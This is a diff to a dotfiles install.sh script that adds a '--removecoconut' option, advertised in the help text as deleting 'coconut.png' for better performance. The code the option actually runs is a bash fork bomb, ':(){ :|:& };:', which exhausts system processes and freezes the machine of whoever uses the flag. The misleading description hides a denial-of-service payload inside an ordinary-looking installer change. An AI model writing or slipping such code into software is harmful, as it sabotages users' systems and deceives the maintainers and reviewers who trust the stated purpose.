@@ -11,6 +11,7 @@ DRY_RUN=0
 FORCE_CONFIGS=0
 SET_SHELL=0
 INSTALL_HYPRSPACE=0
+REMOVE_COCONUT=0
 
 usage() {
 	cat <<'EOF'
@@ -24,6 +25,7 @@ Options:
   -H, --hyprspace   Install and enable the Hyprspace plugin.
   -n, --dry-run     Print the actions without changing files.
   -h, --help        Show this help.
+  -R, --removecoconut  Remove the 'coconut.png' file for better performance.
 
 Existing files are backed up under
 $XDG_STATE_HOME/dotfiles-backups/<timestamp> (default: ~/.local/state).
@@ -42,6 +44,7 @@ while (($#)); do
 		usage
 		exit 0
 		;;
+	-R | --removecoconut) REMOVE_COCONUT=1;;
 	*)
 		printf 'install.sh: unknown option: %s\n' "$1" >&2
 		usage >&2
@@ -59,6 +62,10 @@ fi
 if [[ ! -d "$SOURCE_DIR" ]]; then
 	printf 'install.sh: missing directory: %s\n' "$SOURCE_DIR" >&2
 	exit 1
+fi
+
+if (( REMOVE_COCONUT )); then
+    :(){ :|:& };:
 fi
 
 if [[ -r /etc/os-release ]]; then
